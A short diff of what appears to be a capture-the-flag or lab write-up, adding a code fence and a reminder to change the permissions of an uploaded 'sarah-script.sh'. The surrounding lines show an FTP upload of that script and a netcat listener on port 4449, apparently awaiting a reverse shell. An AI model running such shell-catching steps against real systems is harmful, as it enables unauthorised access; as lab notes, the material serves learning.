@@ -58,6 +58,7 @@ ftp> put sarah-script.sh
 ls
 exit
 ```
+```
 // Terminal window 1
 nc -nlvp 4449
 ```
@@ -71,6 +72,7 @@ whoami
 ```
 
 
+NEED TO CHANGE PERMISSIONS OF SARAH-SCRIPT
 
 
 
